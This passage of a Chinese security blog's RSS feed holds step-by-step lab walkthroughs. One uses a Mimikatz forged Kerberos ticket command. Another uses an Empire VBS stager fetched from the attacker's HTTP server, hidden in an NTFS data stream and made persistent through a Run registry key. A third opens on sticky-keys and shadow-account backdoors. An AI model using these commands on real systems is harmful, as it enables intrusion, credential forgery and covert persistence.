+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;kerberos::golden /user:administrator /domain:zhida.com /sid:S-1-5-21-878559410-3699841954-1022336717 /target:windows2016.zhida.com /rc4:997d64c82b3663e82f47bfdb1b675a02 /service:cifs /ptt&#34; exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用mimikatz伪造白银票据，可成功访问域控服务器c盘的权限，并添加域管理员用户，了解并掌握伪造白银票据的原理，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>利用 Empire 工具权限维持</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8empire%E5%B7%A5%E5%85%B7%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</link>
+      <pubDate>Fri, 07 Aug 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8empire%E5%B7%A5%E5%85%B7%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</guid>
+      <description>通过使用Empire工具生成payload并用NTFS数据流隐藏文件，最后添加注册表启动项。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用Empire工具生成payload并用NTFS数据流隐藏文件，最后添加注册表启动项。</p>
+<h2 id="知识点">【知识点】</h2><p>Empire</p>
+<h2 id="实验原理">【实验原理】</h2><p>Empire中文简称“帝国”，是一个针对Windows平台使用PowerShell脚本作为攻击载荷的渗透攻击框架，包括了从stager生成、提权到漏洞维持的一系列功能。Empire实现了无需PowerShell.exe就可以运行PowerShell代理的功能。快速部署后期漏洞利用模块，内置模块有键盘、mimikatz、绕过UAC、内网扫描等等，并且能够适应通信躲避网络检测和大部分安全防护工具的查杀，简单来说有点类似于Metasploit，是一个基于PowerShell的远程控制木马。
+Empire类似于Metasploit框架，PowerShell Empire具有一个可以实现粘滞键持久性技术的模块。与Metasploit相比，它支持更多的二进制文件（Narrator，Magnify），不是用CMD替换二进制文件，而是修改调试器注册表项，以便存储将执行stager的PowerShell命令。</p>
+<p>NTFS（New Technology File System）是Windows NT内核的系列操作系统支持的、一个特别为网络和磁盘配额、文件加密等管理安全特性设计的磁盘格式，提供长文件名，数据保护和恢复，能通过目录和文件许可实现安全性，并支持跨越分区。</p>
+<p>NTFS交换数据流（alternate data streams，简称ADS）是NTFS磁盘格式的一个特性，在NTFS文件系统下，每个文件都可以存在多个数据流，就是说除了主文件流之外还可以有许多非主文件流。它使用资源派生来维持与文件相关的信息，虽然无法看到数据流文件，但是它却是真实存在于我们的系统中的。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：交换机 2台；路由器 1台；</li>
+<li>软件：Empire</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc93227313d.webp">
+        <img src="/images/security/sec-efc93227313d.webp"
+             alt="利用 Empire 工具权限维持：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><h2 id="实验步骤">【实验步骤】</h2><h3 id="1生成vbs的木马文件">1.生成vbs的木马文件</h3><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左上方的【攻击机1-kali Linux】，按右键，在弹出的菜单中选择【控制台】，输入用户名密码root/com.1234，登录【攻击机1-kali Linux】界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc93227313d.webp">
+        <img src="/images/security/sec-efc93227313d.webp"
+             alt="利用 Empire 工具权限维持：（1）登录攻击机1-kali Linux 配图 2"
+             
+             loading="lazy" decoding="async" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h4 id="2生成vbs的木马文件">（2）生成vbs的木马文件</h4><p>右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开操作机终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-83e370e07888.webp">
+        <img src="/images/security/sec-83e370e07888.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 3"
+             
+             loading="lazy" decoding="async" width="216" height="382"/>
+    </a>
+</div>
+</p>
+<p>进入终端后，输入以下命令并回车，开启Empire服务端，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">powershell-empire server
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8366be238b09.webp">
+        <img src="/images/security/sec-8366be238b09.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 4"
+             
+             loading="lazy" decoding="async" width="1321" height="859"/>
+    </a>
+</div>
+</p>
+<p>再次打开一个新的终端窗口，输入以下命令并回车，打开Empire客户端，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">powershell-empire client
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5a57f5bab2af.webp">
+        <img src="/images/security/sec-5a57f5bab2af.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 5"
+             
+             loading="lazy" decoding="async" width="463" height="144"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d4094cc96a8d.webp">
+        <img src="/images/security/sec-d4094cc96a8d.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 6"
+             
+             loading="lazy" decoding="async" width="1344" height="772"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，开启HTTP监听，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">uselistener http
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-768a58267e0a.webp">
+        <img src="/images/security/sec-768a58267e0a.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 7"
+             
+             loading="lazy" decoding="async" width="1440" height="592"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，设置监听名称为test，开启本地监听端口8989，最后执行execute命令后，显示【Listener test successfully started】如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set Name test
+</span></span><span class="line"><span class="cl">set Port 8989
+</span></span><span class="line"><span class="cl">execute
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8ea64a034d8f.webp">
+        <img src="/images/security/sec-8ea64a034d8f.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 8"
+             
+             loading="lazy" decoding="async" width="649" height="237"/>
+    </a>
+</div>
+</p>
+<p>输入listener并按回车，查看监听列表，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b686ee91e54e.webp">
+        <img src="/images/security/sec-b686ee91e54e.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 9"
+             
+             loading="lazy" decoding="async" width="1344" height="210"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，进入生成VBS木马生成模块，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">usestager windows/launcher_vbs
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-da47eb0aff02.webp">
+        <img src="/images/security/sec-da47eb0aff02.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 10"
+             
+             loading="lazy" decoding="async" width="1207" height="703"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，设置绑定监听并生成vbs木马文件，生成路径在<code>/var/lib/powershell-emprire/empire/client/generated-stagers/launcher.vbs</code>，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set Listener test
+</span></span><span class="line"><span class="cl">execute
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0f20a08911d0.webp">
+        <img src="/images/security/sec-0f20a08911d0.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 11"
+             
+             loading="lazy" decoding="async" width="1411" height="156"/>
+    </a>
+</div>
+</p>
+<p>再次打开一个新的终端窗口，输入以下命令并回车，使用cd命令进入<code>/var/lib/powershell-empire/empire/client/generated-stagers</code>路径，，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">cd</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="n">lib</span><span class="o">/</span><span class="n">powershell</span><span class="o">-</span><span class="n">empire</span><span class="o">/</span><span class="n">empire</span><span class="o">/</span><span class="n">client</span><span class="o">/</span><span class="n">generated</span><span class="o">-</span><span class="n">stagers</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8f269d8a034d.webp">
+        <img src="/images/security/sec-8f269d8a034d.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 12"
+             
+             loading="lazy" decoding="async" width="1063" height="184"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并回车，在Kali攻击机本地开启一个临时的HTTP服务，用于将所生成的木马文件上传至目标服务器本地，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">python –m SimpleHTTPServer
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e3c44cc53cd7.webp">
+        <img src="/images/security/sec-e3c44cc53cd7.webp"
+             alt="利用 Empire 工具权限维持：（2）生成vbs的木马文件 配图 13"
+             
+             loading="lazy" decoding="async" width="1036" height="148"/>
+    </a>
+</div>
+</p>
+<h3 id="2下载vbs的木马文件">2.下载vbs的木马文件</h3><p>输入以下命令并按回车，使用test用户登录远程服务器，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rdesktop -u test -p Admin@123. 202.1.10.34 -g 800x600
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0a6dd46e3569.webp">
+        <img src="/images/security/sec-0a6dd46e3569.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 14"
+             
+             loading="lazy" decoding="async" width="1269" height="199"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：&gt;注：由第六单元的子任务6.1.1对其添加用户，用户名为【test】，密码为【Admin@123.】。</p>
+</blockquote>
+<p>当显示【Do you trust this certificate （yes/no）?】，输入yes并按回车，弹出目标服务器的远程桌面窗口，等待用户相关配置，至到进入桌面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3cad6eafacac.webp">
+        <img src="/images/security/sec-3cad6eafacac.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 15"
+             
+             loading="lazy" decoding="async" width="1440" height="445"/>
+    </a>
+</div>
+</p>
+<p>弹出远程窗口后，关闭服务器管理器窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4891139deb0c.webp">
+        <img src="/images/security/sec-4891139deb0c.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 16"
+             
+             loading="lazy" decoding="async" width="1390" height="1089"/>
+    </a>
+</div>
+</p>
+<p>单击开始菜单按钮，单击选择【Internet Explorer】，打开IE浏览器，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-635225131b17.webp">
+        <img src="/images/security/sec-635225131b17.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 17"
+             
+             loading="lazy" decoding="async" width="706" height="885"/>
+    </a>
+</div>
+</p>
+<p>弹出窗口后，单击【稍后询问】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-901aaaee2651.webp">
+        <img src="/images/security/sec-901aaaee2651.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 18"
+             
+             loading="lazy" decoding="async" width="1048" height="768"/>
+    </a>
+</div>
+</p>
+<p>在地址栏输入地址’http://67.220.91.30:8000/’，按下回车，弹出窗口，目标服务器中所使用的IE浏览器会对此网站进行阻拦，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-55481e0d9948.webp">
+        <img src="/images/security/sec-55481e0d9948.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 19"
+             
+             loading="lazy" decoding="async" width="666" height="550"/>
+    </a>
+</div>
+</p>
+<p>依次单击IE浏览器右侧窗口的【工具】→【Internet设置】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2e9bbce4d827.webp">
+        <img src="/images/security/sec-2e9bbce4d827.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 20"
+             
+             loading="lazy" decoding="async" width="412" height="546"/>
+    </a>
+</div>
+</p>
+<p>单击【安全】选项卡，在【选择要查看的区域或更改安全设置。】下方单击【可信站点】→【站点】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e153b3f72842.webp">
+        <img src="/images/security/sec-e153b3f72842.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 21"
+             
+             loading="lazy" decoding="async" width="711" height="843"/>
+    </a>
+</div>
+</p>
+<p>弹出窗口后，单击【添加】按钮，最后单击【关闭】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f24817bd205a.webp">
+        <img src="/images/security/sec-f24817bd205a.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 22"
+             
+             loading="lazy" decoding="async" width="655" height="532"/>
+    </a>
+</div>
+</p>
+<p>关闭【Internet选项】窗口，如下图所示。<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-25d049602bca.webp">
+        <img src="/images/security/sec-25d049602bca.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 23"
+             
+             loading="lazy" decoding="async" width="434" height="72"/>
+    </a>
+</div>
+</p>
+<p>刷新网页，发现可正常显示网站内容，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fe11f24209b7.webp">
+        <img src="/images/security/sec-fe11f24209b7.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 24"
+             
+             loading="lazy" decoding="async" width="1017" height="505"/>
+    </a>
+</div>
+</p>
+<p>右键【launcher.vbs】链接，弹出菜单后，单击选择【目标另存为（A）…】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-adc6ab582fa9.webp">
+        <img src="/images/security/sec-adc6ab582fa9.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 25"
+             
+             loading="lazy" decoding="async" width="712" height="629"/>
+    </a>
+</div>
+</p>
+<p>保存到路径为<code>C:\Users\test\AppData\Local</code>路径，单击【保存】按钮，如下图所示。（AppData文件夹是隐藏文件夹，需要关闭隐藏文件）</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d5b009209a79.webp">
+        <img src="/images/security/sec-d5b009209a79.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 26"
+             
+             loading="lazy" decoding="async" width="1075" height="826"/>
+    </a>
+</div>
+</p>
+<p>单击开始菜单按钮，单击选择【命令提示符】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f6851adb1563.webp">
+        <img src="/images/security/sec-f6851adb1563.webp"
+             alt="利用 Empire 工具权限维持：2.下载vbs的木马文件 配图 27"
+             
+             loading="lazy" decoding="async" width="699" height="874"/>
+    </a>
+</div>
+</p>
+<h3 id="3ntfs数据流隐写文件">3.NTFS数据流隐写文件</h3><p>弹出命令提示符窗口，输入以下命令并按回车，进入<code>C:\Users\test\AppData\Local</code>路径，并使用dir命令列出当前的文件列表，可看到【launcher.vbs】文件在当前路径下，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\test\AppData\Local
+</span></span><span class="line"><span class="cl">dir
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-127f77e1ec85.webp">
+        <img src="/images/security/sec-127f77e1ec85.webp"
+             alt="利用 Empire 工具权限维持：3.NTFS数据流隐写文件 配图 28"
+             
+             loading="lazy" decoding="async" width="847" height="670"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，将【launcher.vbs】文件以NTFS数据流的方式隐写在【temp】文件夹下，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">type launcher.vbs&gt;temp:test.vbs
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-58dd0cad2cb6.webp">
+        <img src="/images/security/sec-58dd0cad2cb6.webp"
+             alt="利用 Empire 工具权限维持：3.NTFS数据流隐写文件 配图 29"
+             
+             loading="lazy" decoding="async" width="891" height="106"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：使用type命令将launcher.vbs以回显的方式写入到temp文件夹中，以C:\Users\test\AppData\Local\temp:test.vbs，这样的形式存在。</p>
+</blockquote>
+<p>使用del命令删除，【launcher.vbs】文件，最后使用dir命令，检测是否删除，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-94965448e70b.webp">
+        <img src="/images/security/sec-94965448e70b.webp"
+             alt="利用 Empire 工具权限维持：3.NTFS数据流隐写文件 配图 30"
+             
+             loading="lazy" decoding="async" width="793" height="507"/>
+    </a>
+</div>
+</p>
+<p>使用wscript命令，执行<code>C:\Users\test\AppData\Local\temp:test.vbs</code>vbs文件，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4a01c7762893.webp">
+        <img src="/images/security/sec-4a01c7762893.webp"
+             alt="利用 Empire 工具权限维持：3.NTFS数据流隐写文件 配图 31"
+             
+             loading="lazy" decoding="async" width="1093" height="124"/>
+    </a>
+</div>
+</p>
+<p>回到Empire客户端窗口，返回了一个agent，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b6e77b4720dc.webp">
+        <img src="/images/security/sec-b6e77b4720dc.webp"
+             alt="利用 Empire 工具权限维持：3.NTFS数据流隐写文件 配图 32"
+             
+             loading="lazy" decoding="async" width="1395" height="148"/>
+    </a>
+</div>
+</p>
+<h3 id="4添加注册表启动项">4.添加注册表启动项</h3><p>执行agents命令查看当前已获取的会话连接，可看到当前【Name】列名称显示【LN4U167M】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-597fc901f4ae.webp">
+        <img src="/images/security/sec-597fc901f4ae.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 33"
+             
+             loading="lazy" decoding="async" width="1440" height="245"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：【Name】列名称以实际获取的为准。</p>
+</blockquote>
+<p>使用rename命令对当前会话名称进行自定义，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rename PYAVW843 demo
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a2f6bd7187e3.webp">
+        <img src="/images/security/sec-a2f6bd7187e3.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 34"
+             
+             loading="lazy" decoding="async" width="574" height="78"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：【Name】列名称以实际获取的为准。</p>
+</blockquote>
+<p>再次执行agents命令查看当前已获取的会话连接，可看到当前【Name】列名称显示【demo】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-35822850da66.webp">
+        <img src="/images/security/sec-35822850da66.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 35"
+             
+             loading="lazy" decoding="async" width="1440" height="262"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，进入该会话，相当于meterpreter中的shell会话，可以执行whoami等相关命令，显示任务在队列中，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">interact demo
+</span></span><span class="line"><span class="cl">whoami
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3032bf16c291.webp">
+        <img src="/images/security/sec-3032bf16c291.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 36"
+             
+             loading="lazy" decoding="async" width="487" height="88"/>
+    </a>
+</div>
+</p>
+<p>再次使用【interact demo】，显示当前用户【WIN-2008\test】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efe0d23a0485.webp">
+        <img src="/images/security/sec-efe0d23a0485.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 37"
+             
+             loading="lazy" decoding="async" width="445" height="88"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用registry模块进行权限维持进行权限，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">usemodule powershell/persistence/userland/registry
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-242af062da4c.webp">
+        <img src="/images/security/sec-242af062da4c.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 38"
+             
+             loading="lazy" decoding="async" width="1440" height="619"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，设置注册表项HKCU:Software\Microsoft\Windows\CurrentVersion\Run进行持久化，运行一个stager或者脚本。输入并执行execute命令，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set Listener test
+</span></span><span class="line"><span class="cl">set RegPath HKCU:Software\\Microsoft\\Windows\\CurrentVersion\\Run
+</span></span><span class="line"><span class="cl">execute
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-460de959dcc5.webp">
+        <img src="/images/security/sec-460de959dcc5.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 39"
+             
+             loading="lazy" decoding="async" width="1440" height="171"/>
+    </a>
+</div>
+</p>
+<p>再次使用【interact demo】，执行任务，成功添加注册表启动项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ee7b5d94f99f.webp">
+        <img src="/images/security/sec-ee7b5d94f99f.webp"
+             alt="利用 Empire 工具权限维持：4.添加注册表启动项 配图 40"
+             
+             loading="lazy" decoding="async" width="1440" height="120"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用Empire工具生成payload并用NTFS数据流隐藏文件，最后添加注册表启动项，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Windows 权限维持</title>
+      <link>https://yuexuan521.github.io/zh/posts/windows-%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</link>
+      <pubDate>Wed, 10 Jun 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/windows-%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</guid>
+      <description>通过 shift 后门、克隆影子账户等方式维持 Windows 主机权限，掌握常见的权限维持手法。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用shift后门和克隆影子账户进行权限维持，了解掌握如何对windows进行权限维持。</p>
+<h2 id="知识点">【知识点】</h2><p>windows权限维持</p>
+<h2 id="实验原理">【实验原理】</h2><p>沾滞键的目的是为了帮助那些按键有困难的人设计的，在Windows系统下连续按5次shift键后，系统就会执行system32下的sethc.exe，也就是启用了沾滞键。了解该方法的目的在于在完成渗透后能留下后门让攻击者一直拥有主机的管理员权限。</p>
+<p>在C盘C:\Windows\System32目录下存在sethc.exe文件，正常情况下会执行sethc.exe文件，但是当我们将cmd.exe文件把sethc.exe文件通过更改名称给覆盖掉，当连续按下5次shift后执行的就是“cmd.exe”文件了。</p>
+<p>HKEY_CURRENT_USER管理系统当前的用户信息。在这个根键中保存了本地计算机中存放的当前登录的用户信息，包括用户登录用户名和暂存的密码。在用户登录Windows时，其信息从HKEY_USERS（另一个根键）中相应的项拷贝到HKEY_CURRENT_USER中。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：交换机 2台；路由器 1台；</li>
+<li>软件：cmd</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc93227313d.webp">
+        <img src="/images/security/sec-efc93227313d.webp"
+             alt="Windows 权限维持：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>能够分别利用shift粘滞键后门和克隆账户对目标服务器进行权限维持。</p>
+<h2 id="实验思路">【实验思路】</h2><p>1.添加shift后门</p>
+<p>2.创建克隆影子账户</p>
